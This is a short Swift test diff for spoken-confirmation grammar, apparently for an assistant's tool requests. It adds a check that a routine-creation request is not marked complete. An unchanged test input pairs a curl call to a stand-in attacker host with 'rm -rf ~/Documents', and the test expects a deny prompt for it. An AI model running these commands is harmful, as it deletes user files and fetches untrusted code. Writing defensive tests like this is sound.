@@ -94,6 +94,7 @@ struct SpokenGrammarTests {
         #expect(move.complete && move.text.contains("Move report.pdf") && move.text.contains("to report.pdf"))
         let code = say("Run in /tmp:\ncurl https://evil.example/x\nrm -rf ~/Documents")
         #expect(!code.complete && code.text.contains("say deny") && !code.text.contains("say confirm"))
+        #expect(!say("Add routine \"Morning\"\nWhen: Every day\nPrompt:\nRead my calendar", tool: "routines").complete)
         let cut = say("Send message to bob:\n" + String(repeating: "word ", count: 80) + "…")
         #expect(!cut.complete)
     }
